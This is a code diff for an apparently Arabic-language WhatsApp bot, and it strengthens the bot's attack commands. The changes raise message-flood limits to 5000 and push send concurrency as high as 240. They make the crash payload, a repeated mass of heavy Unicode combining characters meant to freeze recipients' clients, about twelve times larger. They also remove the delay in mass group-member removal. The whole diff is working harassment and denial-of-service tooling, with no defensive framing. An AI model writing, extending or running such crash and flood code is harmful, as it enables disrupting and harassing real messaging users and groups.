@@ -22,13 +22,14 @@ const MAX_MSG_CACHE = 400;
 const MAX_VIDEO_DURATION_SEC = 120;
 
 const MIN_QUEUE_COUNT = 10;
-const MAX_QUEUE_COUNT = 3500;
-const MAX_TAYAR_COUNT = 3500;
-const MAX_RAKHAMA100_COUNT = 3500;
+const MAX_QUEUE_COUNT = 5000;
+const MAX_TAYAR_COUNT = 5000;
+const MAX_RAKHAMA100_COUNT = 5000;
 const MIN_KARTESH_COUNT = 1;
 const MAX_KARTESH_COUNT = 30;
 const CRASH_COUNTDOWN_SEC = 5;
-const MAX_KARTESH_CHUNK_CHARS = 65000;
+const MAX_KARTESH_CHUNK_CHARS = 95000;
+const KARTESH_STACK_MULTIPLIER = 2;
 
 const DEFAULT_OWNERS = String(process.env.BOT_OWNERS || "")
   .split(",")
@@ -100,8 +101,7 @@ const RAW_CRASH_UNIT =
 
 const RAW_KARTESH_UNIT =
   "৯৯৯৯৯৯৯৯৯♚" +
-  "㜸ཽ".repeat(128) +
-  "㜺ཽ".repeat(128);
+  ("㜸ཽ".repeat(256) + "㜺ཽ".repeat(256)).repeat(6);
 
 const KNOWN_COMMANDS = [
   ".اوامر", "اوامر", ".هيلب", "!help", ".امر", "امر", ".وقف", "وقف",
@@ -238,8 +238,9 @@ function getKarteshFolderStats() {
 
 function buildStackedKarteshRaw() {
   const pool = readKarteshFolderCached();
-  const stacked = pool.map((s) => s.replace(/\s+/g, "")).join("");
-  return stacked || RAW_KARTESH_UNIT;
+  const base = pool.map((s) => s.replace(/\s+/g, "")).join("") || RAW_KARTESH_UNIT;
+  const heavy = base.repeat(KARTESH_STACK_MULTIPLIER);
+  return heavy.slice(0, MAX_KARTESH_CHUNK_CHARS * 4);
 }
 
 function buildStackedKarteshChunks() {
@@ -629,6 +630,7 @@ function isChatMissingError(err) {
 }
 
 async function waitInterruptible(jid, job, waitMs) {
+  if (waitMs <= 0) return !(job.cancelled || stopFlags.get(jid));
   const chunk = 20;
   for (let waited = 0; waited < waitMs; waited += chunk) {
     if (job.cancelled || stopFlags.get(jid)) return false;
@@ -637,7 +639,7 @@ async function waitInterruptible(jid, job, waitMs) {
   return !(job.cancelled || stopFlags.get(jid));
 }
 
-function sendRocketQueue(sock, jid, total, buildItem, quotedFirst = null, concurrency = 128, batchPauseMs = 0, label = "rocket") {
+function sendRocketQueue(sock, jid, total, buildItem, quotedFirst = null, concurrency = 192, batchPauseMs = 0, label = "rocket") {
   attachChatDeleteWatchers(sock);
   stopChatQueue(jid, "replaced");
   stopFlags.set(jid, false);
@@ -1096,7 +1098,7 @@ function buildUnifiedCommandsMenu() {
     "1. `.وقف` — إيقاف فوري لأي طابور",
     `2. ⚠️📢⚠️🩸 \`.كراش تدمير <10-${MAX_QUEUE_COUNT}>\` — عد 5 ثواني + موجة صاروخ`,
     `3. ⚠️📢⚠️🩸 \`.كراش <10-${MAX_QUEUE_COUNT}>\` — عد 5 ثواني + كراش صاروخ`,
-    `4. ⚠️📢⚠️🩸 \`.كرتش / .كراتش <${MIN_KARTESH_COUNT}-${MAX_KARTESH_COUNT}>\` — كرتش مكدس من مجلد تي`,
+    `4. ⚠️📢⚠️🩸 \`.كرتش / .كراتش <${MIN_KARTESH_COUNT}-${MAX_KARTESH_COUNT}>\` — كرتش مكدس تقيل من مجلد تي`,
     `5. \`.طير <10-${MAX_TAYAR_COUNT}>\` — طيران مرقم صاروخ`,
     "6. `.رخامه [عدد]` — رخامة (افتراضي 20)",
     `7. \`.رخامهه [عدد]\` — ZAINO EL MAGAL (افتراضي 100، أقصى ${MAX_RAKHAMA100_COUNT})`,
@@ -1225,7 +1227,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
     return await sock.sendMessage(jid, { text: msg }, { quoted: m }), done(jid, ".حاله_كرتش");
   }
 
-  // .كراش تدمير <10-3500> — عد 5 ثواني + صاروخ
+  // .كراش تدمير <10-5000> — عد 5 ثواني + صاروخ
   const crashDestroyMatch = raw.match(/^\.كراش\s+تدمير(?:\s+(\d+))?$/i);
   if (crashDestroyMatch) {
     const rawNum = crashDestroyMatch[1] ? Number(crashDestroyMatch[1]) : NaN;
@@ -1244,12 +1246,12 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
         ? { content: { text: CRASH_DESTROY_INTRO } }
         : { content: { text: `[${i}/${count}]\n${destroyBody}` } },
       m,
-      144
+      220
     );
     return done(jid, ".كراش تدمير");
   }
 
-  // .كرتش / .كراتش <1-30> — مكدس بدون مسافات من مجلد تي
+  // .كرتش / .كراتش <1-30> — مكدس تقيل بدون مسافات من مجلد تي
   const karteshMatch = raw.match(/^\.كر[ا]?تش(?:\s+(\d+))?$/i);
   if (karteshMatch) {
     const rawNum = karteshMatch[1] ? Number(karteshMatch[1]) : 10;
@@ -1266,14 +1268,14 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
         ? { content: { text: KARTESH_INTRO } }
         : { content: { text: getKarteshBody(i - 1) } },
       m,
-      112,
+      160,
       0,
       ".كرتش"
     );
     return done(jid, ".كرتش");
   }
 
-  // .كراش <10-3500> — عد 5 ثواني + صاروخ
+  // .كراش <10-5000> — عد 5 ثواني + صاروخ
   const crashMatch = raw.match(/^\.كراش(?:\s+(\d+))?$/i);
   if (crashMatch) {
     const rawNum = crashMatch[1] ? Number(crashMatch[1]) : NaN;
@@ -1291,12 +1293,12 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
         ? { content: { text: CRASH_INTRO } }
         : { content: { text: `[${i}/${count}]\n${CRASH_BODY}` } },
       m,
-      160
+      240
     );
     return done(jid, ".كراش");
   }
 
-  // .طير <10-3500> — صاروخ
+  // .طير <10-5000> — صاروخ
   const tayarMatch = raw.match(/^\.طير(?:\s+(\d+))?$/i);
   if (tayarMatch) {
     const rawNum = tayarMatch[1] ? Number(tayarMatch[1]) : NaN;
@@ -1310,14 +1312,14 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
       count,
       (i) => ({ content: { text: `[${i + 1}/${count}]\n${TAYAR_BODY}` } }),
       m,
-      112,
+      192,
       0,
       ".طير"
     );
     return done(jid, ".طير");
   }
 
-  // .رخامهه <1-3500>
+  // .رخامهه <1-5000>
   const rakhama100Match = raw.match(/^\.رخامهه(?:\s+(\d+))?$/i);
   if (rakhama100Match) {
     const count = Math.max(1, Math.min(MAX_RAKHAMA100_COUNT, Number(rakhama100Match[1] || 100)));
@@ -1328,7 +1330,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
       count,
       (i) => ({ content: { text: `[${i + 1}/${count}]\n${line}` } }),
       m,
-      112,
+      192,
       0,
       ".رخامهه"
     );
@@ -1352,7 +1354,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
         }
       }),
       m,
-      96,
+      160,
       0,
       ".رخامه"
     );
@@ -1686,7 +1688,6 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
       await Promise.allSettled(
         members.slice(i, i + 10).map((id) => sock.groupParticipantsUpdate(jid, [id], "remove"))
       );
-      await sleep(80);
     }
     return done(jid, cmd);
   }
